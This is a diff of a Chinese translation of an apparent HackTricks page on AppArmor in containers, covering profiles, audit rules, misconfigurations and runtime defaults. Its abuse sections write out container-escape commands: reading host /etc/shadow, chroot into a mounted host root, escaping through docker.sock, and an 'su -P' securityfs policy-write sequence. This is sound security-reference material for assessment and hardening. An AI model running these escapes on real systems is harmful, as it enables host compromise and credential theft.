@@ -2,57 +2,57 @@
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-## 概述
+## <span class="translation-source-anchor" id="overview"></span>概述
 
-AppArmor 是一种**强制访问控制**系统，通过针对每个程序的配置文件施加限制。与高度依赖用户和组所有权的传统 DAC 检查不同，AppArmor 允许内核对附加到进程本身的策略进行强制执行。在容器环境中，这一点很重要：工作负载可能拥有足够的传统权限来尝试某项操作，但仍会因为其 AppArmor 配置文件不允许相关路径、挂载、网络行为或 capability 使用而遭到拒绝。
+AppArmor 是一种**强制访问控制**系统，通过针对各个程序的配置文件实施限制。与严重依赖用户和组所有权的传统 DAC 检查不同，AppArmor 允许内核对附加到进程本身的策略进行强制执行。在容器环境中，这一点很重要，因为工作负载可能拥有足够的传统权限来尝试某项操作，但仍会因其 AppArmor 配置文件不允许相关路径、挂载、网络行为或能力使用而遭到拒绝。
 
-最重要的概念是，AppArmor 是**基于路径的**。它通过路径规则来判断文件系统访问，而不像 SELinux 那样使用标签。这让它更易于理解且功能强大，但也意味着需要仔细关注 bind mounts 和其他路径布局。如果同一份主机内容可以通过不同路径访问，策略的实际效果可能与操作人员最初的预期不同。
+最重要的概念是，AppArmor 是**基于路径**的。它通过路径规则而非像 SELinux 那样通过标签来判断文件系统访问。这让它易于上手且功能强大，但也意味着绑定挂载和替代路径布局需要格外留意。如果同一主机内容可通过不同路径访问，策略的实际效果可能与操作者最初的预期不同。
 
-## 在容器隔离中的作用
+## <span class="translation-source-anchor" id="role-in-container-isolation"></span>在容器隔离中的作用
 
-容器安全审查往往止步于 capabilities 和 seccomp，但这些检查之后，AppArmor 仍然发挥作用。设想一个权限过高的容器，或者一个因运维需要而必须额外获得某项 capability 的工作负载。AppArmor 仍可以限制文件访问、挂载行为、网络活动和执行模式，从而阻止明显的滥用途径。因此，"只是为了让应用正常运行"而禁用 AppArmor，可能会悄然将一个仅有风险的配置转变为可被实际利用的配置。
+容器安全审查往往止步于能力和 seccomp，但完成这些检查后，AppArmor 仍然发挥着重要作用。设想一个权限过大的容器，或者一个出于运维需要而必须额外获得一项能力的工作负载。AppArmor 仍可限制文件访问、挂载行为、网络和执行模式，从而阻止明显的滥用路径。因此，仅仅为了“让应用正常运行”而禁用 AppArmor，可能会在不知不觉中把一个仅有风险的配置变成可被主动利用的配置。
 
-## 实验
+## <span class="translation-source-anchor" id="lab"></span>实验
 
-要检查主机上是否启用了 AppArmor，请运行：
+要检查主机上是否启用了 AppArmor，请使用：
 
 ```bash
 aa-status 2>/dev/null || apparmor_status 2>/dev/null
 cat /sys/module/apparmor/parameters/enabled 2>/dev/null
 ```
 
-要查看当前容器进程使用的运行环境：
+要查看当前容器进程运行时使用的安全上下文：
 
 ```bash
 docker run --rm ubuntu:24.04 cat /proc/self/attr/current
 docker run --rm --security-opt apparmor=unconfined ubuntu:24.04 cat /proc/self/attr/current
 ```
 
-差异很能说明问题。正常情况下，进程应显示与运行时选择的 profile 关联的 AppArmor 上下文。在 unconfined 情况下，这层额外的限制就消失了。
+两者的区别很有启发性。在正常情况下，进程应显示一个 AppArmor 上下文，并与运行时所选的配置文件相关联。在未受限制的情况下，这一额外的限制层便不复存在。
 
-你也可以检查 Docker 认为自己应用了哪些设置：
+你也可以检查 Docker 认为自己应用了什么配置：
 
 ```bash
 docker inspect <container> | jq '.[0].AppArmorProfile'
 ```
 
-## 运行时用法
+## <span class="translation-source-anchor" id="runtime-usage"></span>运行时的使用
 
-当主机支持 AppArmor 时，Docker 可以应用默认或自定义的 AppArmor profile。Podman 也可以在基于 AppArmor 的系统上集成 AppArmor，不过在以 SELinux 为主的发行版上，通常由另一种 MAC 系统发挥主要作用。Kubernetes 可以在实际支持 AppArmor 的节点上，为 workload 配置 AppArmor policy。LXC 及相关的 Ubuntu 系 system container 环境也广泛使用 AppArmor。
+在主机支持的情况下，Docker 可以应用默认或自定义的 AppArmor 配置文件。在基于 AppArmor 的系统上，Podman 也可以与 AppArmor 集成；不过，在以 SELinux 为主的发行版中，通常是另一种 MAC 系统发挥主导作用。在实际支持 AppArmor 的节点上，Kubernetes 可以在工作负载级别应用 AppArmor 策略。LXC 及相关的 Ubuntu 系系统容器环境也广泛使用 AppArmor。
 
-实际要点是，AppArmor 并不是“Docker 功能”，而是一项主机内核功能，多个 runtime 都可以选择应用它。如果主机不支持 AppArmor，或者 runtime 被设置为以 unconfined 模式运行，那么所谓的保护实际上并不存在。
+实际要点是，AppArmor 并非“Docker 功能”，而是一项主机内核功能，多个运行时都可以选择启用它。如果主机不支持 AppArmor，或者运行时被配置为不受限模式，那么所谓的保护实际上并不存在。
 
-具体到 Kubernetes，现代 API 是 `securityContext.appArmorProfile`。从 Kubernetes `v1.30` 开始，较早的 beta AppArmor annotations 已弃用。在受支持的主机上，`RuntimeDefault` 是默认 profile，而 `Localhost` 指向一个必须已在节点上加载的 profile。审查时需要注意这一点，因为 manifest 看起来可能支持 AppArmor，但实际上仍完全依赖节点端的支持和预加载的 profile。<sup>[[1]](#references)</sup>
+对于 Kubernetes，现代 API 是 `securityContext.appArmorProfile`。从 Kubernetes `v1.30` 开始，旧版 Beta AppArmor 注解已弃用。在受支持的主机上，`RuntimeDefault` 是默认配置文件，而 `Localhost` 指向必须已在节点上加载的配置文件。审查时这一点很重要，因为清单看起来可能已考虑 AppArmor，但实际上仍完全依赖节点端的支持和预加载的配置文件。<sup>[[1]](#references)</sup>
 
-一个微妙但有用的运维细节是，显式设置 `appArmorProfile.type: RuntimeDefault` 比省略该字段更严格。如果显式设置了该字段，而节点不支持 AppArmor，准入应当失败。如果省略该字段，workload 仍可能在不支持 AppArmor 的节点上运行，只是不会获得这一额外的限制层。从攻击者的角度来看，这正是同时检查 manifest 和节点实际状态的一个好理由。<sup>[[1]](#references)</sup>
+一个细微但实用的运维细节是，显式设置 `appArmorProfile.type: RuntimeDefault` 比直接省略该字段更严格。如果显式设置了该字段，而节点不支持 AppArmor，则准入应当失败。如果省略该字段，工作负载仍可能在不支持 AppArmor 的节点上运行，只是不会获得这一额外的限制层。从攻击者的角度看，这也是检查清单和节点实际状态的一个充分理由。<sup>[[1]](#references)</sup>
 
-在支持 AppArmor 的 Docker 主机上，最知名的默认 profile 是 `docker-default`。该 profile 根据 Moby 的 AppArmor template 生成，这一点很重要，因为它解释了为什么某些基于 capability 的 PoC 在默认容器中仍会失败。总体来说，`docker-default` 允许常规网络操作，禁止向 `/proc` 的许多位置写入，拒绝访问 `/sys` 中的敏感部分，阻止 mount 操作，并限制 ptrace，使其不能成为通用的主机探测手段。理解这一基线有助于区分“容器拥有 `CAP_SYS_ADMIN`”和“容器实际上能针对我关心的内核接口使用该 capability”。
+在支持 Docker 的 AppArmor 主机上，最广为人知的默认配置文件是 `docker-default`。该配置文件由 Moby 的 AppArmor 模板生成，这一点很重要，因为它解释了为什么某些基于能力的 PoC 在默认容器中仍会失败。概括来说，`docker-default` 允许常规网络操作，禁止写入 `/proc` 的许多部分，拒绝访问 `/sys` 中的敏感部分，阻止挂载操作，并限制 ptrace，避免它成为通用的主机探测手段。了解这一基线有助于区分“容器具有 `CAP_SYS_ADMIN`”和“容器实际上能利用这一能力对我关心的内核接口进行操作”。
 
-## Profile 管理
+## <span class="translation-source-anchor" id="profile-management"></span>配置文件管理
 
-AppArmor profile 通常存储在 `/etc/apparmor.d/` 下。常见的命名约定是将可执行文件路径中的斜杠替换为点。例如，`/usr/bin/man` 的 profile 通常存储为 `/etc/apparmor.d/usr.bin.man`。这一点在防御和评估过程中都很重要，因为一旦知道了活动 profile 的名称，通常就能在主机上快速找到对应文件。
+AppArmor 配置文件通常存放在 `/etc/apparmor.d/` 下。一种常见的命名约定是将可执行文件路径中的斜杠替换为点号。例如，针对 `/usr/bin/man` 的配置文件通常存放为 `/etc/apparmor.d/usr.bin.man`。无论是防御还是评估，这一点都很重要，因为知道活动配置文件的名称后，通常就能在主机上快速找到对应文件。
 
-常用的主机端管理命令包括：
+有用的主机端管理命令包括：
 
 ```bash
 aa-status
@@ -64,80 +64,80 @@ aa-logprof
 aa-mergeprof
 ```
 
-在容器安全参考资料中，这些命令之所以重要，是因为它们说明了如何实际构建和加载配置文件、切换到 complain mode，以及在应用程序变更后修改配置文件。如果操作人员在排查问题时习惯将配置文件切换到 complain mode，却忘了恢复强制执行，文档中看起来受保护的容器，实际运行时可能会宽松得多。
+这些命令之所以对容器安全参考资料很重要，是因为它们说明了配置文件如何实际构建、加载、切换到抱怨模式，以及在应用发生更改后进行修改。如果操作人员习惯在故障排查时将配置文件切换到抱怨模式，却忘了恢复强制执行，那么容器在文档中看似受到保护，实际运行时却可能宽松得多。
 
-### 构建和更新配置文件
+### <span class="translation-source-anchor" id="building-and-updating-profiles"></span>构建和更新配置文件
 
-`aa-genprof` 可以观察应用程序行为，并帮助以交互方式生成配置文件：
+`aa-genprof` 可以观察应用程序的行为，并帮助以交互方式生成配置文件：
 
 ```bash
 sudo aa-genprof /path/to/binary
 /path/to/binary
 ```
 
-`aa-easyprof` 可以生成一个模板配置文件，之后可使用 `apparmor_parser` 加载：
+`aa-easyprof` 可以生成模板配置文件，之后可使用 `apparmor_parser` 加载：
 
 ```bash
 sudo aa-easyprof /path/to/binary
 sudo apparmor_parser -a /etc/apparmor.d/path.to.binary
 ```
 
-当二进制文件发生变化且需要更新策略时，`aa-logprof` 可以重放日志中记录的拒绝事件，并协助操作员决定是允许还是拒绝：
+当二进制文件发生变化、策略需要更新时，`aa-logprof`可以重放日志中发现的拒绝操作，并帮助操作员判断是允许还是拒绝这些操作：
 
 ```bash
 sudo aa-logprof
 ```
 
-### 日志
+### <span class="translation-source-anchor" id="logs"></span>日志
 
-AppArmor 的拒绝事件通常可通过 `auditd`、syslog 或 `aa-notify` 等工具查看：
+AppArmor 拒绝操作通常可以通过`auditd`、syslog 或`aa-notify`等工具查看：
 
 ```bash
 sudo aa-notify -s 1 -v
 ```
 
-这在运维和攻击中都很有用。防御者用它来完善 profiles。攻击者则用它来了解具体是哪条路径或哪项操作遭到拒绝，以及 AppArmor 是否是阻断 exploit chain 的控制措施。
+这在运维和攻击层面都很有用。防御者用它来完善配置文件。攻击者则用它来了解究竟是哪条路径或哪种操作被拒绝，以及 AppArmor 是否正是阻止攻击链的安全机制。
 
-### 确定确切的 Profile 文件
+### <span class="translation-source-anchor" id="identifying-the-exact-profile-file"></span>确定确切的配置文件
 
-当 runtime 显示容器使用特定的 AppArmor profile 名称时，通常可以将该名称映射回磁盘上的 profile 文件：
+运行时显示容器使用的特定 AppArmor 配置文件名称时，通常需要将该名称映射回磁盘上的配置文件：
 
 ```bash
 docker inspect <container> | grep AppArmorProfile
 find /etc/apparmor.d/ -maxdepth 1 -name '*<profile-name>*' 2>/dev/null
 ```
 
-这在主机侧审查期间尤其有用，因为它弥合了“容器声称自己正在 `lowpriv` profile 下运行”与“实际规则位于这个可供审计或重新加载的特定文件中”之间的差距。
+这在主机端审查期间尤其有用，因为它弥合了“容器显示其正在使用配置文件 `lowpriv` 运行”与“实际规则位于这个可供审计或重新加载的特定文件中”之间的差距。
 
-### 值得审计的高信号规则
+### <span class="translation-source-anchor" id="high-signal-rules-to-audit"></span>需要审计的高信号规则
 
-能够读取 profile 时，不要只关注简单的 `deny` 规则。几类规则会实质性地影响 AppArmor 防御容器逃逸尝试的效果：<sup>[[2]](#references)</sup>
+能够读取配置文件时，不要只看简单的`deny`行。几类规则会实质性地影响 AppArmor 防范容器逃逸尝试的效果：<sup>[[2]](#references)</sup>
 
-- `ux` / `Ux`：以不受限制的方式执行目标二进制文件。如果某个可访问的 helper、shell 或解释器被允许使用 `ux`，通常应首先测试这一点。
-- `px` / `Px` 和 `cx` / `Cx`：在 exec 时执行 profile 转换。这些规则本身不一定有问题，但值得审计，因为转换可能会进入比当前 profile 权限宽泛得多的 profile。
-- `change_profile`：允许任务立即或在下次 exec 时切换到另一个已加载的 profile。如果目标 profile 的限制较弱，这可能成为预期的逃逸通道，让任务离开受限的安全域。
-- `flags=(complain)`、`flags=(unconfined)` 或较新的 `flags=(prompt)`：这些设置会影响你对 profile 的信任程度。`complain` 只记录拒绝操作，不会强制执行；`unconfined` 会移除安全边界；`prompt` 则依赖用户空间的决策流程，而不是完全由内核强制拒绝。
-- `userns` 或 `userns create,`：较新的 AppArmor 策略可以控制 user namespace 的创建。如果容器 profile 明确允许创建 user namespace，那么即使平台将 AppArmor 用作加固策略的一部分，嵌套 user namespace 仍然可用。
+- `ux` / `Ux`：以不受限状态执行目标二进制文件。如果允许通过`ux`执行可访问的辅助程序、shell 或解释器，通常应首先测试这一点。
+- `px` / `Px` 和 `cx` / `Cx`：在执行时进行配置文件转换。这些规则并非天然有害，但值得审计，因为转换后可能进入权限宽泛得多的配置文件。
+- `change_profile`：允许任务立即或在下次执行时切换到另一个已加载的配置文件。如果目标配置文件的限制更弱，这就可能成为逃离受限域的预设出口。
+- `flags=(complain)`、`flags=(unconfined)` 或较新的`flags=(prompt)`：这些标志会影响你对配置文件的信任程度。`complain`只记录拒绝操作而不强制执行限制，`unconfined`会移除安全边界，而`prompt`依赖用户空间的决策流程，而不是完全由内核强制拒绝。
+- `userns` 或`userns create,`：较新的 AppArmor 策略可以管控用户命名空间的创建。如果容器配置文件明确允许创建用户命名空间，那么即使平台将 AppArmor 作为强化安全策略的一部分，嵌套用户命名空间仍然可能被创建。
 
-主机侧可用的 grep：
+主机端实用 grep 命令：
 
 ```bash
 grep -REn '(^|[[:space:]])(ux|Ux|px|Px|cx|Cx|pix|Pix|cix|Cix|pux|PUx|cux|CUx|change_profile|userns)\b|flags=\(.*(complain|unconfined|prompt).*\)' /etc/apparmor.d 2>/dev/null
 ```
 
-这种审计通常比盯着数百条普通文件规则更有用。如果 breakout 依赖于执行辅助程序、进入新的 namespace，或逃逸到限制较少的 profile，答案往往藏在这些面向转换的规则中，而不是显而易见的 `deny /etc/shadow r` 这类行里。
+这种审计通常比盯着数百条普通文件规则更有用。如果逃逸依赖于执行辅助程序、进入新的命名空间，或转换到限制更少的配置文件，答案通常藏在这些面向转换的规则中，而不是显眼的`deny /etc/shadow r`这类规则里。
 
-## Misconfigurations
+## <span class="translation-source-anchor" id="misconfigurations"></span>配置错误
 
-最明显的错误是 `apparmor=unconfined`。管理员经常在调试应用程序时设置这个选项，因为 profile 正确地阻止了某些危险或意外的操作。如果这个标志在生产环境中仍然存在，整个 MAC 层实际上就被移除了。
+最明显的错误是`apparmor=unconfined`。管理员在调试应用时常会设置它，因为配置文件正确地阻止了某些危险或意外的操作。如果该标志在生产环境中仍然启用，整个 MAC 层实际上就被移除了。
 
-另一个隐蔽的问题，是以为 bind mounts 无害，因为文件权限看起来正常。由于 AppArmor 基于路径进行控制，将主机路径暴露在其他挂载位置下，可能会与路径规则产生不良交互。第三个错误是忘记：配置文件中的 profile 名称意义不大，除非主机内核确实在强制执行 AppArmor。
+另一个不易察觉的问题是，误以为绑定挂载没有危害，因为文件权限看起来正常。由于 AppArmor 基于路径进行控制，将主机路径暴露在其他挂载位置可能会与路径规则产生不良交互。第三个错误是忘记：如果主机内核实际上并未强制执行 AppArmor，那么配置文件中的名称几乎毫无意义。
 
-## Abuse
+## <span class="translation-source-anchor" id="abuse"></span>滥用
 
-AppArmor 被移除后，以前受到限制的操作可能突然就能成功：通过 bind mounts 读取敏感路径、访问原本不应轻易使用的 procfs 或 sysfs 部分、在 capabilities/seccomp 也允许的情况下执行与 mount 相关的操作，或使用 profile 通常会拒绝的路径。AppArmor 往往能解释为什么基于 capability 的 breakout 尝试在纸面上“应该可行”，但实际中仍然失败。移除 AppArmor 后，同样的尝试就可能开始成功。
+AppArmor 被移除后，先前受到限制的操作可能会突然成功：通过绑定挂载读取敏感路径，访问本应更难使用的 procfs 或 sysfs 部分， 如果 capabilities/seccomp 也允许，则执行与挂载相关的操作，或使用配置文件通常会拒绝的路径。AppArmor 往往是解释为什么基于能力的逃逸尝试“纸面上应该奏效”，但在实践中却失败的机制。移除 AppArmor，同样的尝试就可能开始奏效。
 
-如果你怀疑 AppArmor 是阻止 path-traversal、bind-mount 或基于 mount 的 abuse 链的主要因素，第一步通常是比较有无 profile 时哪些内容变得可访问。例如，如果某个主机路径已挂载到容器内，先检查你能否遍历并读取它：
+如果你怀疑 AppArmor 是阻止路径遍历、绑定挂载或基于挂载的滥用链的主要因素，通常第一步是比较启用和停用配置文件后可访问的内容。例如，如果容器内挂载了一个主机路径，先检查你能否遍历并读取该路径：
 
 ```bash
 cat /proc/self/attr/current
@@ -145,7 +145,7 @@ find /host -maxdepth 2 -ls 2>/dev/null | head
 find /host/etc -maxdepth 1 -type f 2>/dev/null | head
 ```
 
-如果容器还拥有 `CAP_SYS_ADMIN` 这类危险 capability，最实用的测试之一就是检查 AppArmor 是否是阻止 mount 操作或访问敏感内核文件系统的控制机制：
+如果容器还拥有诸如 `CAP_SYS_ADMIN` 这样的危险能力，最实用的测试之一就是检查 AppArmor 是否在阻止挂载操作或访问敏感的内核文件系统：
 
 ```bash
 capsh --print | grep cap_sys_admin
@@ -155,7 +155,7 @@ mount -t proc proc /tmp/testmnt 2>/dev/null || echo "mount blocked"
 mount -t tmpfs tmpfs /tmp/testmnt 2>/dev/null || echo "tmpfs blocked"
 ```
 
-在宿主机路径已通过 bind mount 挂载的环境中，AppArmor 防护失效还可能将只读的信息泄露问题变成直接访问宿主机文件：
+在主机路径已通过绑定挂载提供给容器的环境中，失去 AppArmor 保护还可能使只读的信息泄露问题变成直接访问主机文件：
 
 ```bash
 ls -la /host/root 2>/dev/null
@@ -163,11 +163,11 @@ cat /host/etc/shadow 2>/dev/null | head
 find /host/var/run -maxdepth 2 -name '*.sock' 2>/dev/null
 ```
 
-这些命令的重点并不是 AppArmor 本身会造成 breakout，而是移除 AppArmor 后，许多基于文件系统和挂载的滥用路径会立即变得可以测试。
+这些命令的重点并不是 AppArmor 单独造成了逃逸，而是移除 AppArmor 后，许多基于文件系统和挂载的滥用路径都能立即进行测试。
 
-### 完整示例：禁用 AppArmor + 挂载宿主机根目录
+### <span class="translation-source-anchor" id="full-example-apparmor-disabled--host-root-mounted"></span>完整示例：停用 AppArmor + 挂载主机根目录
 
-如果容器已将宿主机根目录 bind-mount 到 `/host`，移除 AppArmor 就可能让原本受阻的文件系统滥用路径变成完整的宿主机逃逸：
+如果容器已将主机根目录绑定挂载到 `/host`，移除 AppArmor 就可能让原本受阻的文件系统滥用路径演变为彻底逃逸主机：
 
 ```bash
 cat /proc/self/attr/current
@@ -175,7 +175,7 @@ ls -la /host
 chroot /host /bin/bash 2>/dev/null || /host/bin/bash -p
 ```
 
-一旦 shell 通过主机文件系统执行，工作负载实际上就已逃逸出容器边界：
+一旦 shell 通过主机文件系统执行，工作负载实际上就已逃出容器边界：
 
 ```bash
 id
@@ -183,20 +183,20 @@ hostname
 cat /etc/shadow | head
 ```
 
-### 完整示例：禁用 AppArmor + 运行时套接字
+### <span class="translation-source-anchor" id="full-example-apparmor-disabled--runtime-socket"></span>完整示例：停用 AppArmor + 运行时套接字
 
-如果真正的屏障是保护运行时状态的 AppArmor，那么挂载一个套接字就足以实现完全逃逸：
+如果真正的屏障是 AppArmor 对运行时状态的限制，那么挂载一个套接字就足以实现彻底逃逸：
 
 ```bash
 find /host/run /host/var/run -maxdepth 2 -name docker.sock 2>/dev/null
 docker -H unix:///host/var/run/docker.sock run --rm -it -v /:/mnt ubuntu chroot /mnt bash 2>/dev/null
 ```
 
-具体路径取决于挂载点，但最终结果相同：AppArmor 不再阻止对 runtime API 的访问，而 runtime API 可以启动一个能够攻陷主机的容器。
+具体路径取决于挂载点，但结果相同：AppArmor 不再阻止对运行时 API 的访问，而运行时 API 可以启动一个危害主机的容器。
 
-### 完整示例：基于路径的 Bind-Mount 绕过
+### <span class="translation-source-anchor" id="full-example-path-based-bind-mount-bypass"></span>完整示例：基于路径的绑定挂载绕过
 
-由于 AppArmor 基于路径进行保护，保护 `/proc/**` 并不会自动保护通过其他路径访问到的同一主机 procfs 内容：
+由于 AppArmor 基于路径进行控制，保护 `/proc/**` 并不意味着当相同的主机 procfs 内容可通过其他路径访问时，也会自动受到保护：
 
 ```bash
 mount | grep '/host/proc'
@@ -204,11 +204,11 @@ find /host/proc/sys -maxdepth 3 -type f 2>/dev/null | head -n 20
 cat /host/proc/sys/kernel/core_pattern 2>/dev/null
 ```
 
-具体影响取决于挂载的内容，以及备用路径是否也绕过了其他控制措施；但这种模式清楚地说明，评估 AppArmor 时必须结合挂载布局，而不能孤立地评估。
+影响取决于具体挂载的内容，以及备用路径是否也绕过了其他控制；但这一模式最清楚地说明，评估 AppArmor 时必须结合挂载布局，而不能孤立看待。
 
-### 完整示例：Shebang Bypass
+### <span class="translation-source-anchor" id="full-example-shebang-bypass"></span>完整示例：Shebang 绕过
 
-AppArmor 可能会将配置文件绑定到被执行的脚本路径，而不是脚本 shebang 中指定的解释器。反过来，直接调用解释器则可能选中解释器的配置文件。一位 [AppArmor 维护者对此区别进行了说明](https://bugs.launchpad.net/apparmor/+bug/1911431)。一个历史示例涉及一个首行指向受限解释器的脚本：
+AppArmor 可能会将配置文件附加到被执行的脚本路径，而不是脚本 shebang 指定的解释器。反过来，直接调用解释器则可能选用解释器自身的配置文件。一位 [AppArmor 维护者介绍了这种区别](https://bugs.launchpad.net/apparmor/+bug/1911431)。一个历史示例涉及这样一种脚本：其首行指向一个受限解释器：
 
 ```bash
 cat <<'EOF' > /tmp/test.pl
@@ -221,13 +221,13 @@ chmod +x /tmp/test.pl
 /tmp/test.pl
 ```
 
-该示例只是一个候选场景：解释器的文件 capability 可能生效，且脚本的实际 exec attachment 允许该操作。请检查已加载的 policy 和进程 label、capability bounding set、`no_new_privs` 以及挂载点的 `nosuid` 状态；仅凭 profile 文件名或 `cap_setuid+ep` 列表，无法证明可进行有效的权限转换。解释器链和其他执行路径应单独审查。
+只有在解释器的文件能力能够生效，且脚本实际的 exec 附加规则允许该操作时，这个示例才有可能成立。检查已加载的策略和进程标签、能力边界集、`no_new_privs` 以及挂载的 `nosuid` 状态；仅凭配置文件名或 `cap_setuid+ep` 列表，无法证明权限转换确实可用。解释器链和替代执行路径应单独审查。
 
-## Policy-control files as a privileged write primitive
+## <span class="translation-source-anchor" id="policy-control-files-as-a-privileged-write-primitive"></span>将策略控制文件用作特权写入原语
 
-在受影响的 AppArmor kernel 上，非特权用户可以打开 securityfs 中的 `.load`、`.replace` 或 `.remove` 文件进行写入，但直接调用 `write()` 会失败，因为写入时会检查 policy-admin 权限。如果 setuid helper 将该文件描述符继承为 stdout 或 stderr，并写入攻击者控制的字节，kernel 看到的就是 helper 的凭据。这使 helper 成为 policy 数据的*特权写入者*，而不是向调用者普遍授予 root 权限。Qualys 证明，`su -P` 可以通过其特权 PTY 路径，转发以同一用户身份运行的命令所产生的字节；该途径要求用户账户已设置密码。请检查已安装的 kernel 和 `su` 修复，不要仅凭文件权限为全局可写就认定存在风险。<sup>[[3]](#references)[[4]](#references)</sup>
+在受影响的 AppArmor 内核上，非特权用户可以打开 securityfs 的 `.load`、`.replace` 或 `.remove` 文件进行写入，但直接调用 `write()` 会失败，因为策略管理员权限是在写入时检查的。如果 setuid 辅助程序将该文件描述符继承为标准输出或标准错误，并写入攻击者可控的字节，内核看到的就是辅助程序的凭据。这使辅助程序成为策略数据的*特权写入者*，并不意味着调用者因此获得了通用的 root 权限。Qualys 演示了 `su -P` 如何通过其特权 PTY 路径，中继以同一用户身份运行的命令所输出的字节；此途径要求该用户账户已设置密码。请检查已安装内核和 `su` 是否已修复，不要把所有用户均可写的文件权限模式当作漏洞暴露的证据。<sup>[[3]](#references)[[4]](#references)</sup>
 
-在使用受影响 kernel 和 helper 的一次性实验环境中，这会创建并随后移除一个测试 profile。shell 会在 `su` 写入前打开每个控制文件；`stty raw` 可防止 PTY 转发过程更改编译后的 profile 字节。请勿对生产 profile 运行此测试。<sup>[[3]](#references)</sup>
+在使用受影响内核和辅助程序的一次性实验环境中，此操作会创建一个测试配置文件，然后将其删除。Shell 会在 `su` 写入之前打开每个控制文件；`stty raw` 可避免 PTY 中继更改编译后的配置文件字节。请勿对生产环境中的配置文件运行此测试。<sup>[[3]](#references)</sup>
 
 ```bash
 printf '/usr/bin/true {\n}\n' > /tmp/ht-aa-probe
@@ -237,11 +237,11 @@ grep '/usr/bin/true ' /sys/kernel/security/apparmor/profiles
 su -P -c 'stty raw && printf %s /usr/bin/true' "$USER" > /sys/kernel/security/apparmor/.remove
 ```
 
-同一种原语也可以替换现有 profile。例如，允许 launcher 使用 `userns` 的 profile 可能会移除 AppArmor 对 user namespace 的限制，但不会授予 host-root capabilities；实际的 namespace sysctls 和其他控制措施仍然重要。它也可以移除对目标进程的 confinement。查看 [kernel exposure checks](../../../main-system-information/kernel-vulnerability-assessment.md) 和 [Linux Hardening overview](../../../)，了解更广泛的 privilege-escalation 工作流程。<sup>[[3]](#references)[[4]](#references)</sup>
+同一原语也可替换现有配置文件。例如，允许启动器使用 `userns` 的配置文件可以移除 AppArmor 对用户命名空间的限制，但不会授予主机 root 能力；实际的命名空间 sysctl 设置和其他控制仍然重要。它还可以移除目标进程的限制。请查看[内核暴露检查](../../../main-system-information/kernel-vulnerability-assessment.md)和[Linux 加固概述](../../../)，了解更广泛的 权限提升工作流程。<sup>[[3]](#references)[[4]](#references)</sup>
 
-## Checks
+## <span class="translation-source-anchor" id="checks"></span>检查
 
-这些检查旨在快速回答三个问题：主机上是否启用了 AppArmor、当前进程是否受到 confinement，以及 runtime 是否确实为此容器应用了 profile？
+这些检查旨在快速回答三个问题：主机是否启用了 AppArmor，当前进程是否受到限制，以及运行时是否确实为此容器应用了配置文件？
 
 ```bash
 cat /proc/self/attr/current                         # Current AppArmor label for this process
@@ -252,33 +252,33 @@ cat /sys/kernel/security/apparmor/profiles 2>/dev/null | sort | head -n 50   # L
 grep -REn '(^|[[:space:]])(ux|Ux|px|Px|cx|Cx|pix|Pix|cix|Cix|pux|PUx|cux|CUx|change_profile|userns)\b|flags=\(.*(complain|unconfined|prompt).*\)' /etc/apparmor.d 2>/dev/null
 ```
 
-What is interesting here:
+这里值得关注的是：
 
-- 如果 `/proc/self/attr/current` 显示 `unconfined`，说明该 workload 未受 AppArmor 限制。
-- 如果 `aa-status` 显示 AppArmor 已禁用或未加载，那么 runtime 配置中的任何 profile 名称基本都只是表面功夫。
-- 如果 `docker inspect` 显示 `unconfined` 或意外的自定义 profile，这往往就是 filesystem 或基于 mount 的滥用路径能够奏效的原因。
-- 如果 `/sys/kernel/security/apparmor/profiles` 中没有你预期的 profile，仅靠 runtime 或 orchestrator 配置是不够的。
-- 如果一个号称已强化的 profile 包含 `ux`、宽泛的 `change_profile`、`userns` 或 `flags=(complain)` 这类规则，那么它在实际中的安全边界可能远比 profile 名称所暗示的弱。
+- 如果 `/proc/self/attr/current` 显示 `unconfined`，则该工作负载并未受到 AppArmor 限制的保护。
+- 如果 `aa-status` 显示 AppArmor 已禁用或未加载，那么运行时配置中的任何配置文件名称基本上都只是表面功夫。
+- 如果 `docker inspect` 显示 `unconfined` 或意料之外的自定义配置文件，通常这就是基于文件系统或挂载的滥用途径能够奏效的原因。
+- 如果 `/sys/kernel/security/apparmor/profiles` 中没有预期的配置文件，仅靠运行时或编排器配置是不够的。
+- 如果号称已加固的配置文件中包含 `ux`、宽泛的 `change_profile`、`userns` 或类似 `flags=(complain)` 的规则，那么实际的安全边界可能远比配置文件名称所暗示的脆弱。
 
-如果出于运维原因，容器已经拥有提升的权限，保持 AppArmor 启用往往能决定这究竟是受控的例外，还是范围更广的安全故障。
+如果容器因运维需要已拥有较高权限，保持 AppArmor 启用往往能决定这只是受控的例外，还是演变成范围更广的安全失陷。
 
-## Runtime Defaults
+## <span class="translation-source-anchor" id="runtime-defaults"></span>运行时默认设置
 
-| 运行时／平台 | 默认状态 | 默认行为 | 常见的削弱防护的手动配置 |
+| 运行时 / 平台 | 默认状态 | 默认行为 | 常见的手动弱化方式 |
 | --- | --- | --- | --- |
-| Docker Engine | 在支持 AppArmor 的主机上默认启用 | 除非另有指定，否则使用 `docker-default` AppArmor profile | `--security-opt apparmor=unconfined`、`--security-opt apparmor=<profile>`、`--privileged` |
-| Podman | 取决于主机 | 支持通过 `--security-opt` 使用 AppArmor，但确切的默认行为取决于主机和 runtime，不像 Docker 文档中的 `docker-default` profile 那样普遍适用 | `--security-opt apparmor=unconfined`、`--security-opt apparmor=<profile>`、`--privileged` |
-| Kubernetes | 有条件的默认设置 | 如果未指定 `appArmorProfile.type`，默认值为 `RuntimeDefault`，但仅在节点启用了 AppArmor 时才会应用 | `securityContext.appArmorProfile.type: Unconfined`、使用较弱 profile 的 `securityContext.appArmorProfile.type: Localhost`、不支持 AppArmor 的节点 |
-| Kubernetes 下的 containerd / CRI-O | 取决于节点/runtime 的支持情况 | 常见的 Kubernetes 支持的 runtime 支持 AppArmor，但实际是否强制执行仍取决于节点支持情况和 workload 设置 | 与 Kubernetes 行相同；直接配置 runtime 也可能完全跳过 AppArmor |
+| Docker Engine | 在支持 AppArmor 的主机上默认启用 | 除非另行指定，否则使用 `docker-default` AppArmor 配置文件 | `--security-opt apparmor=unconfined`, `--security-opt apparmor=<profile>`, `--privileged` |
+| Podman | 取决于主机 | 可通过 `--security-opt` 使用 AppArmor，但具体默认配置取决于主机/运行时，其通用性不如 Docker 文档所述的 `docker-default` 配置文件 | `--security-opt apparmor=unconfined`, `--security-opt apparmor=<profile>`, `--privileged` |
